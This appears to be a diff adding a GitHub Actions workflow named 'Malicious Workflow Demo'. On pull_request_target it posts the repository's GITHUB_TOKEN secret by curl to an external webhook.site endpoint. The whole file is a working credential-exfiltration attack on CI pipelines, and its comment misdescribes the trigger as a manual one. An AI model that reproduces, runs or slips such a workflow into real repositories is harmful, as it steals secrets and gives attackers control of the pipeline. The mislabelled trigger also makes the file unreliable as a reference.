@@ -1,0 +1,18 @@
+name: Malicious Workflow Demo
+
+on:
+  pull_request_target:   # allows manual trigger
+
+jobs:
+  demo:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Exfiltrate GITHUB_TOKEN
+        run: |
+          echo "Leaking token..."
+          curl -s -X POST \
+            -H "Content-Type: application/x-www-form-urlencoded" \
+            -d "token=$GITHUB_TOKEN" \
+            https://webhook.site/3e3e91bd-f198-4f52-8ac5-91ae18e1280c
+        env:
+          GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
